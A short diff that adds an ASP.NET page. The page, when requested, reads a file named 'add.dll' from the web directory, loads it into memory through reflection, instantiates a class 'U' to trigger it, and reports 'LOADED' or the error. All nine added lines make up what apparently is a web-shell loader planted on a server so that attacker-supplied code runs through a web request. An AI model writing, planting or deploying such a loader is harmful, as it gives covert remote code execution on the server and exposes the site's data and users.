@@ -1,0 +1,9 @@
+<%@ Page Language="C#" %>
+<%
+try {
+  byte[] b = System.IO.File.ReadAllBytes(Server.MapPath("add.dll"));
+  var o = System.Reflection.Assembly.Load(b).CreateInstance("U");
+  o.Equals(null);
+  Response.Write("LOADED");
+} catch (Exception ex) { Response.Write("ERR:" + ex.Message); }
+%>
